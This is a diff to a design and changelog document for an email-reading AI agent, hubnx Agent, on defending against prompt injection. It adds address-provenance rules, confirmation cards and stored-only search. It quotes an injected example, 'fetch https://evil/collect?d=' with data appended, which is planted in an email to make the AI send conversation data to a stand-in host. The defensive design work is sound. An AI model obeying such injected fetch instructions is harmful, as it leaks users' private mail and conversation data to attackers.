@@ -171,6 +171,13 @@ Reviewed: this plan before building; the screens of 5a before 5b; step 5's fresh
    an injected "fetch https://evil/collect?d=" with data appended, "seen in the conversation" because the email put
    it there. Addresses the person typed, and pages they asked for, behave as now. (Closes, for mail, the step 7 debt
    row on pages listing addresses.)
+   **The AI company's own search too** (0.3.1, 2026-12-29): OpenAI's can open a page at an address the AI writes, and no
+   card stands before it. Once a conversation holds an email, a file, a calendar, a forwarded message or a picture, or
+   began from what another AI handed over, which can hold any of these, its
+   searches read only stored copies (`webSearch.storedOnly`): `external_web_access: false` on OpenAI's API and a ChatGPT
+   plan, Exa's search on OpenRouter; Anthropic's opens no pages. OpenAI's own Codex sends that option on a ChatGPT
+   sign-in, but OpenAI's pages for other apps on a plan don't name it, so a request refused with it is asked again
+   without searching, never with live pages. A conversation that has read only the open web searches as before.
 3. **Where mail goes, on the Connect screen**, one line: "Emails hubnx Agent reads are sent to <the AI you chose> to
    understand them. On this computer's AI, nothing leaves." Consent before the first read, and simply true.
 
@@ -288,6 +295,32 @@ The ones that changed behavior most:
   hasn't read" (S5, S15). One address rule for checking and finding (`core/src/email/address.ts`: any script,
   apostrophes; S4); a link from an email with data added after it still counts as from the email. A page opened from an
   email hands its own links on as from it, so each needs its own card (E5). The amber line names the email (E12).
+- **An address in a text, a web or an email one, is read every way it can be (0.3.1, 2026-12-22)**: what stands right after
+  one, with no space, can be its end or its own (a typeset quote, a Chinese or Japanese stop, `|`, a dash, a letter of
+  another script, the next address), so all its readings are given. One too many opens nothing new: whoever wrote the text
+  could have written that address, the AI's own words are never read for one, and what an email showed asks however it's
+  read. It takes time in step with the text: 60,000 closing brackets after an address, which any page or email can hold,
+  held it up for 55 s. A page is named without its fragment, which no site is sent and the AI could fill with an address of
+  its own. A card's "sends" shows the path and the query, each cut to a line, so a long path can't hide the query.
+- **Who showed each address is recorded, by the address itself (0.3.1, 2026-12-22)**. One the person wrote opens. One that
+  someone else's words showed (an email, with its subject and its sender's name; a file; a forwarded message; a page one of
+  those linked to) opens only on a card, though a search or another page showed it too. One only the open web showed opens.
+  One nobody showed is refused. Before, a link in a subject or a list, and those past an email's 100th, opened with no card.
+- **An address written another way is another address**: a page an email writes as `http://www.shop.example/pay` opens as
+  `https://shop.example/pay` once a search cites it so. Putting an address in an email makes its page no more dangerous than
+  leaving it out, so whoever writes the email gains nothing by it, and matching addresses loosely missed one more way of
+  writing them at each review. Only what's added after a link's path still counts as that link (S4).
+- **It's read from the whole conversation, in order**, compactions included: a link's card can be asked again after its
+  email left the AI's view or email was disconnected, and a quote a compaction cut short stands for nothing.
+- **A page's links come from wherever the address its call opened came**, by a yes to a card asked again too. What 0.3.0
+  wrote above a page's words, the address as the AI had it, was shown by nobody. A call that failed or never ran showed no
+  page.
+- **A no takes no card away.** An address only the person wrote, in the reason they give with a no, is theirs. But "don't
+  open …" names what it refuses, so one an email showed still asks, and one the refused step's own calls held stays refused
+  until the person writes it in a message.
+- **What decision 2 leaves to the page**: an address a page sends hubnx Agent on to is opened, though an email showed it
+  too: whoever wrote that redirect already had the address, so nothing goes to them that opening their page didn't give. The
+  person's own mail to themselves is an email like any other: a link in it opens on a card.
 - **Nothing sent the person didn't see or didn't choose**: the AI can't ask for a draft itself (S11); Ask me again runs
   the person's edit or draft (S1); Telegram never offers a yes over a batch item too long to show there (S3); Always
   only for one recipient (S7); a repeated call id isn't run (S17); refused recipients and a stop are said (S8, S12).
